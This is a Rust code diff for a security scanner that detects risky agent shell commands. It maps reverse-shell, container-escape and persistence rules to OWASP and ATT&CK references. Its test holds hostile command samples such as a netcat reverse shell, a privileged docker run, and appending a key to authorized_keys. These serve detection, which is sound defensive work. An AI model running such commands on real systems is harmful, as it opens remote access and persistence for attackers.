@@ -33,6 +33,20 @@ pub fn scan_agentic(argv: &[String]) -> Option<AgenticFinding> {
     check_persistence_tamper(argv)
 }
 
+/// The `owasp_ref` of a finding, read off the rule and the detail that its
+/// token keeps.
+pub(crate) fn reference(rule: &str, detail: &str) -> Option<&'static str> {
+    match rule {
+        "reverse-shell" => Some("OWASP-ASI05 / ATT&CK-T1059"),
+        "container-escape" => Some("OWASP-ASI02 / ATT&CK-T1611"),
+        "persistence-tamper" if detail.starts_with("crontab ") => {
+            Some("OWASP-ASI02 / ATT&CK-T1053.003")
+        }
+        "persistence-tamper" => Some("OWASP-ASI02 / ATT&CK-T1098.004"),
+        _ => None,
+    }
+}
+
 pub(crate) fn check_agentic(argv: &[String]) -> Option<Checked> {
     let hit = scan_agentic(argv)?;
     let code = match hit.rule_id {
@@ -535,6 +549,24 @@ mod tests {
 
     fn s(words: &[&str]) -> Vec<String> {
         words.iter().map(|w| (*w).to_string()).collect()
+    }
+
+    #[test]
+    fn a_token_keeps_enough_to_find_the_reference() {
+        for argv in [
+            &["nc", "-e", "/bin/sh", "10.0.0.1", "4444"][..],
+            &["docker", "run", "--privileged", "alpine"],
+            &["crontab", "jobs.cron"],
+            &["tee", "/etc/systemd/system/x.service"],
+            &["echo", "key", ">>", "~/.ssh/authorized_keys"],
+        ] {
+            let hit = scan_agentic(&s(argv)).unwrap();
+            assert_eq!(
+                reference(hit.rule_id, &hit.detail),
+                Some(hit.owasp_ref),
+                "{argv:?}"
+            );
+        }
     }
 
     #[test]
